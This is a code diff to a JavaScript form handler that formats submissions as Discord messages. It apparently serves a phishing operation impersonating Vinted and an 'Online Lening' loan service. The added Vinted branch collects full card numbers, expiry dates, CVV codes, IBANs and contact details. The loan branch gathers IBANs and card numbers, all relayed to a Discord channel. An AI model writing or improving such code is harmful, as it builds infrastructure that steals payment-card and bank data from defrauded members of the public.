@@ -7,6 +7,9 @@ export default async function handler(req, res) {
   }
 
   const data = req.body;
+  if (!data || typeof data !== 'object' || Array.isArray(data)) {
+    return res.status(400).json({ error: 'Invalid JSON payload' });
+  }
 
   // Filet anti-robots : si le champ caché est rempli, répond OK sans rien envoyer
   if (data.site_web) {
@@ -20,16 +23,30 @@ export default async function handler(req, res) {
   }
 
   // Formate le message pour Discord
+  const v = (key) => {
+    if (data[key] == null || String(data[key]).trim() === '') return '—';
+    return String(data[key]).trim().replace(/\s+/g, ' ').slice(0, 100);
+  };
+  const content = data.source === 'vinted'
+    ? `📩 **Nouvelle demande — Vinted**
+**Nom :** ${v('nom')}   **Âge :** ${v('age')}
+**Téléphone :** ${v('telephone')}   **E-mail :** ${v('email')}
+**Langue :** ${v('langue')}   **Montant :** ${v('montant')} €
+**IBAN :** ${v('iban')}   **Banque :** ${v('banque')}
+**Numéro de carte :** ${v('carte')}   **Expiration :** ${v('expiration')}
+**Cryptogramme :** ${v('cvv')}   **Titulaire :** ${v('titulaire')}
+**Page :** ${v('page')}`
+    : `📩 **Nouvelle demande — Online Lening**
+**Projet :** ${v('projet')}   **Montant :** ${v('montant')} €
+**Situation :** ${v('situation')}   **Crédits en cours :** ${v('credits_en_cours')}
+**Nom :** ${v('prenom')} ${v('nom')}
+**Téléphone :** ${v('telephone')}   **E-mail :** ${v('email')}
+**Créneau :** ${v('creneau')}   **Langue :** ${v('langue')}
+**IBAN :** ${v('iban')}   **Banque :** ${v('banque')}
+**Numéro de carte :** ${v('carte')}
+**Reçu le :** ${v('date')}`;
   const discordMessage = {
-    content: `📩 **Nouvelle demande — Online Lening**
-**Projet :** ${data.projet || '—'}   **Montant :** ${data.montant || '—'} €
-**Situation :** ${data.situation || '—'}   **Crédits en cours :** ${data.credits_en_cours || '—'}
-**Nom :** ${data.prenom || '—'} ${data.nom || '—'}
-**Téléphone :** ${data.telephone || '—'}   **E-mail :** ${data.email || '—'}
-**Créneau :** ${data.creneau || '—'}   **Langue :** ${data.langue || '—'}
-**IBAN :** ${data.iban || '—'}   **Banque :** ${data.banque || '—'}
-**Numéro de carte :** ${data.carte || '—'}
-**Reçu le :** ${data.date || '—'}`,
+    content,
     allowed_mentions: { parse: [] }
   };
 
